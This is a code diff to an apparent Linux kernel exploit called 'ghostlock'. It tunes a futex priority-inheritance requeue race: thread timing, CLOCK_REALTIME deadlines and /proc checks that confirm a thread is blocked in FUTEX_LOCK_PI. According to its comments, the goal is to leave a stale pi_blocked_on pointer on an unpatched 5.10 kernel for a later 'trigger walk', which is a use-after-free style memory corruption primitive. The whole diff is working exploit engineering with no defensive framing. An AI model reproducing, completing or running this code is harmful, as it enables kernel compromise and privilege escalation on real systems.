@@ -19,6 +19,8 @@
 #include "support/trial_log.hpp"
 
 #include <cstring>
+#include <fcntl.h>
+#include <sys/syscall.h>
 
 using namespace ghostlock;
 
@@ -47,6 +49,143 @@ namespace {
 } // namespace
 
 namespace ghostlock::race {
+    namespace {
+        /* pass12 (PR#960 fix 1): shared settle/wait/chain-timeout policy used
+         * by run(), the owner thread, the consumer and reset(). One source
+         * keeps the ordering check meaningful everywhere: the chain deadline
+         * must sit strictly between the post-requeue settle and the waiter
+         * timeout, or the requeue races the owner's cleanup. */
+        constexpr uint32_t kFastRepairSettleUs = 5000;
+        constexpr uint32_t kFastRepairWaitUs = 20000;
+        constexpr uint32_t kChainTimeoutFloorUs = 10000;
+        constexpr uint32_t kOwnerQueueDeadlineMs = 200;
+
+        uint32_t route_settle_us() noexcept {
+            return session::g_exploit_session.race.fast_repair.load()
+                       ? kFastRepairSettleUs
+                       : session::g_exploit_session.profile.race_setup_settle_us();
+        }
+
+        uint32_t route_waiter_timeout_us() noexcept {
+            if (session::g_exploit_session.race.fast_repair.load()) {
+                return kFastRepairWaitUs;
+            }
+            constexpr uint64_t kMicrosPerMilli = 1000;
+            return static_cast<uint32_t>(
+                static_cast<uint64_t>(
+                    session::g_exploit_session.profile.race_route_wait_ms()) *
+                kMicrosPerMilli);
+        }
+
+        /* The owner must still be queued on chain_futex when the requeue runs,
+         * and must time out before the waiter's cleanup. Derive the deadline
+         * from the race setup settle (not the W1 verification delay), leaving
+         * at least one settle interval after the requeue. Returns 0 when the
+         * profile's ordering cannot satisfy both constraints. */
+        uint32_t chain_timeout_us() noexcept {
+            const uint32_t settle_us = route_settle_us();
+            const uint32_t waiter_us = route_waiter_timeout_us();
+            if (waiter_us == 0) return 0;
+            uint64_t chain_us = settle_us != 0
+                                    ? static_cast<uint64_t>(settle_us) * 2
+                                    : 100000;
+            if (chain_us < kChainTimeoutFloorUs) chain_us = kChainTimeoutFloorUs;
+            if (waiter_us != 0 &&
+                chain_us >= static_cast<uint64_t>(waiter_us)) {
+                chain_us = static_cast<uint64_t>(waiter_us) / 2;
+            }
+            if (chain_us <= settle_us) return 0;
+            return static_cast<uint32_t>(chain_us);
+        }
+
+        bool read_proc_line(const char *path, char *buffer, size_t capacity) noexcept {
+            const int32_t fd = open(path, O_RDONLY | O_CLOEXEC);
+            if (fd < 0) return false;
+            const ssize_t n = read(fd, buffer, capacity - 1);
+            (void) close(fd);
+            if (n <= 0) return false;
+            buffer[n] = 0;
+            return true;
+        }
+
+        /* A pre-syscall flag only proves intent. /proc/self/task/<tid>/syscall
+         * reports the syscall a blocked task is actually sleeping in, so the
+         * main thread can wait for FUTEX_LOCK_PI instead of guessing. Older or
+         * restricted kernels may mask it; wchan still names the rt_mutex sleep
+         * point there. */
+        bool owner_queued_on_chain(int32_t tid) noexcept {
+            char path[64];
+            char line[256];
+            (void) snprintf(path, sizeof(path), "/proc/self/task/%d/syscall", tid);
+            if (read_proc_line(path, line, sizeof(line))) {
+                if (strncmp(line, "running", 7) != 0) {
+                    long syscall_nr = -1;
+                    unsigned long op = 0;
+                    if (sscanf(line, "%ld %*s %lx", &syscall_nr, &op) == 2) {
+                        if (syscall_nr == SYS_futex &&
+                            (op & static_cast<unsigned long>(FUTEX_CMD_MASK)) ==
+                                static_cast<unsigned long>(FUTEX_LOCK_PI)) {
+                            return true;
+                        }
+                        /* A different syscall means the owner is not parked on
+                         * the chain futex yet (or already timed out). */
+                        if (syscall_nr >= 0) return false;
+                    }
+                } else {
+                    return false;
+                }
+            }
+            (void) snprintf(path, sizeof(path), "/proc/self/task/%d/wchan", tid);
+            if (read_proc_line(path, line, sizeof(line))) {
+                if (strstr(line, "rt_mutex") != nullptr ||
+                    strstr(line, "futex") != nullptr) {
+                    return true;
+                }
+            }
+            /* Some builds hide syscall/wchan. Between storing owner_tid and the
+             * chain lock the only blocking point is FUTEX_LOCK_PI, so an
+             * uninterruptible/sleeping state is still evidence of queueing. */
+            (void) snprintf(path, sizeof(path), "/proc/self/task/%d/stat", tid);
+            if (read_proc_line(path, line, sizeof(line))) {
+                char *rparen = strrchr(line, ')');
+                if (rparen != nullptr && rparen[1] == ' ' &&
+                    (rparen[2] == 'S' || rparen[2] == 'D')) {
+                    return true;
+                }
+            }
+            return false;
+        }
+
+        bool wait_for_owner_chain_queue(const PiRace &race) noexcept {
+            struct timespec started{};
+            SYSCHK(clock_gettime(CLOCK_MONOTONIC, &started));
+            int32_t tid = 0;
+            for (;;) {
+                if (race.owner_stop.load() || race.owner_chain_done.load()) {
+                    return false;
+                }
+                tid = race.owner_tid.load();
+                if (tid > 0) break;
+                if (runtime_time::runtime_elapsed_ms(&started) >=
+                    static_cast<double>(kOwnerQueueDeadlineMs)) {
+                    return false;
+                }
+                usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
+            }
+            for (;;) {
+                if (race.owner_stop.load() || race.owner_chain_done.load()) {
+                    return false;
+                }
+                if (owner_queued_on_chain(tid)) return true;
+                if (runtime_time::runtime_elapsed_ms(&started) >=
+                    static_cast<double>(kOwnerQueueDeadlineMs)) {
+                    return false;
+                }
+                usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
+            }
+        }
+    } // namespace
+
     void *waiter_thread(void *arg) {
         auto *race = static_cast<PiRace *>(arg);
         const memory::WriteRequest *request = race->request;
@@ -65,21 +204,15 @@ namespace ghostlock::race {
             usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
         struct timespec timeout;
         SYSCHK(clock_gettime(CLOCK_MONOTONIC, &timeout));
-        if (race->fast_repair.load()) {
-            timeout.tv_nsec += 20000000L;
-            if (timeout.tv_nsec >= 1000000000L) {
-                timeout.tv_sec++;
-                timeout.tv_nsec -= 1000000000L;
-            }
-        } else {
-            uint64_t wait_ns =
-                    static_cast<uint64_t>(session::g_exploit_session.profile.race_route_wait_ms()) * 1000000ULL;
-            timeout.tv_sec += static_cast<time_t>(wait_ns / 1000000000ULL);
-            timeout.tv_nsec += static_cast<long>(wait_ns % 1000000000ULL);
-            if (timeout.tv_nsec >= 1000000000L) {
-                timeout.tv_sec++;
-                timeout.tv_nsec -= 1000000000L;
-            }
+        /* pass12 (PR#960 fix 1): single timeout source shared with the owner's
+         * chain-deadline ordering check (route_waiter_timeout_us()). */
+        const uint64_t wait_ns =
+                static_cast<uint64_t>(route_waiter_timeout_us()) * 1000ULL;
+        timeout.tv_sec += static_cast<time_t>(wait_ns / 1000000000ULL);
+        timeout.tv_nsec += static_cast<long>(wait_ns % 1000000000ULL);
+        if (timeout.tv_nsec >= 1000000000L) {
+            timeout.tv_sec++;
+            timeout.tv_nsec -= 1000000000L;
         }
         /* pass6.2: park/woke events + word snapshots. The park event and the
          * snapshot land before waiter_waiting.store(1): no durable I/O may
@@ -88,8 +221,9 @@ namespace ghostlock::race {
                                   &race->target_futex, &race->chain_futex);
         support::trial_thread_event("waiter", "park");
         race->waiter_waiting.store(1);
-        support::futex_op(&race->wait_futex, FUTEX_WAIT_REQUEUE_PI, 0, &timeout,
-                          &race->target_futex, 0);
+        errno = 0;
+        (void) support::futex_op(&race->wait_futex, FUTEX_WAIT_REQUEUE_PI, 0,
+                                 &timeout, &race->target_futex, 0);
         support::trial_thread_event("waiter", "woke");
         support::trial_futex_snap("waiter_after_park", &race->wait_futex,
                                   &race->target_futex, &race->chain_futex);
@@ -141,14 +275,54 @@ namespace ghostlock::race {
             return nullptr;
         }
         race->owner_started.store(1);
-        /* Owner takes chain_futex BEFORE the requeue, matching the upstream
-         * route: chain_futex is owned by the waiter thread, so the requeue's
-         * chain walk reports -EDEADLK and its error path calls remove_waiter
-         * in the cmp_requeue caller's context. That call clears current's
-         * (not the proxied task's) pi_blocked_on - the unpatched shape that
-         * leaves the waiter's pi_blocked_on dangling at its stack waiter,
-         * which the trigger walk needs. */
-        support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
+        /* Original chain design (pass12 note): the owner holds target_futex,
+         * the waiter parks with FUTEX_WAIT_REQUEUE_PI and the requeue fails
+         * with EAGAIN; the waiter's own timeout then wakes it and it runs the
+         * route. Owner takes chain_futex BEFORE the requeue, matching the
+         * upstream route: chain_futex is owned by the waiter thread, so the
+         * requeue's chain walk reports -EDEADLK and its error path calls
+         * remove_waiter in the cmp_requeue caller's context. That call clears
+         * current's (not the proxied task's) pi_blocked_on - the unpatched
+         * shape that leaves the waiter's pi_blocked_on dangling at its stack
+         * waiter, which the trigger walk needs. The main thread waits for this
+         * task to actually enter FUTEX_LOCK_PI (see wait_for_owner_chain_queue)
+         * before it requeues. */
+        const int32_t owner_tid = static_cast<int32_t>(syscall(SYS_gettid));
+        race->owner_tid.store(owner_tid);
+        {
+            /* pass12 (PR#960 fix 1 core finding): the chain deadline is an
+             * ABSOLUTE CLOCK_REALTIME timespec. On the target 5.10 kernel a
+             * monotonic-derived deadline was interpreted as already past and
+             * silently prevented the PI cycle, so the owner never queued. */
+            struct timespec ct;
+            SYSCHK(clock_gettime(CLOCK_REALTIME, &ct));
+            long chain_ns = static_cast<long>(chain_timeout_us()) * 1000L;
+            if (chain_ns <= 0) {
+                pr_error("owner chain timeout ordering invalid\n");
+                chain_ns = static_cast<long>(kChainTimeoutFloorUs) * 1000L;
+            }
+            ct.tv_nsec += chain_ns;
+            if (ct.tv_nsec >= 1000000000L) {
+                ct.tv_sec += ct.tv_nsec / 1000000000L;
+                ct.tv_nsec %= 1000000000L;
+            }
+            errno = 0;
+            long cr = support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, &ct,
+                                        nullptr, 0);
+            pr_info("owner chain timed lock ret=%ld errno=%d\n", cr, errno);
+        }
+        /* pass12 (PR#960 fix 1): release target IMMEDIATELY after the chain
+         * attempt - before the waiter's timeout cleanup runs.
+         * rt_mutex_cleanup_proxy_lock() then takes the lock itself and skips
+         * remove_waiter(), leaving the stale pi_blocked_on in place for the
+         * trigger walk. */
+        if (lock_target == 0) {
+            errno = 0;
+            (void) support::futex_op(&race->target_futex, FUTEX_UNLOCK_PI, 0,
+                                     nullptr, nullptr, 0);
+            /* No exit-time unlock reads lock_target anymore (see below), so
+             * the PR's lock_target = -1 sentinel would be a dead store. */
+        }
         race->owner_chain_done.store(1);
         /* pass6.8 (DIAGNOSIS13 §3): owner timeline points + the requeue ->
          * owner_chain_done delta. route_done_at_store=1 (the waiter releases
@@ -169,8 +343,11 @@ namespace ghostlock::race {
         support::trial_futex_snap("owner_chain_acquired", &race->wait_futex,
                                   &race->target_futex, &race->chain_futex);
         while (!race->owner_stop.load()) sleep(1);
-        if (lock_target == 0 && !getenv("GL_KEEP_LOCK"))
-            support::futex_op(&race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
+        /* pass12 (PR#960 fix 1): target_futex was released immediately after
+         * the chain attempt above, so no exit-time unlock remains (the
+         * GL_KEEP_LOCK debug gate that guarded it goes with it; the backend
+         * unwind override is untouched). The chain_futex release below stays:
+         * it is the pass5 dead-owner-word fix and is unconditional. */
         /* pass6, crash #11: release chain_futex before exiting. The waiter's
          * FUTEX_UNLOCK_PI hands chain_futex to this thread via PI handoff, and
          * a thread exiting while holding a PI futex leaves a dead-owner word
@@ -222,11 +399,19 @@ namespace ghostlock::race {
          * not the pinned one. Verify the mask took, retry once, then yield so
          * the thread is actually on the pinned core before the race window. */
         cpu_set_t allowed{};
+        bool pinned = false;
+        int32_t pin_error = 0;
         for (int32_t attempt = 0; attempt < 2; attempt++) {
-            kernel::pin_to_core(static_cast<size_t>(pin_cpu));
+            /* pass12 (PR#960 fix 1): a rejected affinity stops the race dirty
+             * instead of silently co-locating the workers. */
+            pinned = kernel::pin_to_core(static_cast<size_t>(pin_cpu));
+            if (!pinned) pin_error = errno;
             if (sched_getaffinity(0, sizeof(allowed), &allowed) == 0 &&
                 CPU_ISSET(pin_cpu, &allowed)) break;
             sched_yield();
+        }
+        if (!pinned) {
+            support::fail_stop_dirty_race("consumer cpu affinity", pin_error);
         }
         sched_yield();
         char mask[128];
@@ -977,6 +1162,14 @@ namespace ghostlock::race {
             support::fail_stop_dirty_race("reset with live PI workers", EBUSY);
         }
         session::g_exploit_session.race.fast_repair.store(fast_repair);
+        /* pass12 (PR#960 fix 1): reject profile orderings where the chain
+         * deadline cannot sit between the requeue settle and the waiter
+         * timeout, before any worker starts. */
+        if (chain_timeout_us() == 0) {
+            support::fail_stop_dirty_race(
+                "chain timeout must sit between the requeue settle and the waiter timeout",
+                EINVAL);
+        }
     }
 } // namespace ghostlock::race
 
@@ -990,9 +1183,28 @@ ghostlock::route::RouteStatus ghostlock::race::PiRace::run() noexcept {
     while (!waiter_waiting.load() || !owner_started.load())
         usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
     pr_info("[route] waiter parked; owner started\n");
-    usleep(fast_repair.load()
-               ? 5000
-               : session::g_exploit_session.profile.race_setup_settle_us());
+    /* pass12 (PR#960 fix 1): wait until the owner is actually sleeping in
+     * FUTEX_LOCK_PI on the chain futex before requeueing, so the PI cycle
+     * owner->chain->waiter exists when the requeue runs and the requeue
+     * returns -EDEADLK. A pre-syscall flag is not enough: the owner can be
+     * descheduled before it enters the kernel. */
+    if (!wait_for_owner_chain_queue(*this)) {
+        pr_warning("[route] owner did not queue on chain before deadline\n");
+        return route::RouteStatus{
+            .code = route::ROUTE_DIRTY_FAILURE,
+            .step = 22,
+            .error_number = ETIMEDOUT,
+        };
+    }
+    usleep(route_settle_us());
+    if (owner_chain_done.load() || owner_stop.load()) {
+        pr_warning("[route] owner left the chain before requeue\n");
+        return route::RouteStatus{
+            .code = route::ROUTE_DIRTY_FAILURE,
+            .step = 22,
+            .error_number = ETIMEDOUT,
+        };
+    }
     /* pass7.0 (DIAGNOSIS15): the PRE-REQUEUE walk gate. gl68/gl69 proved the
      * pass6.9 consumer gate runs too late for the arm decision: CMP_REQUEUE_PI
      * enters the kernel ~948 ms BEFORE the deposit lands (gl69: FUTEXOP enter
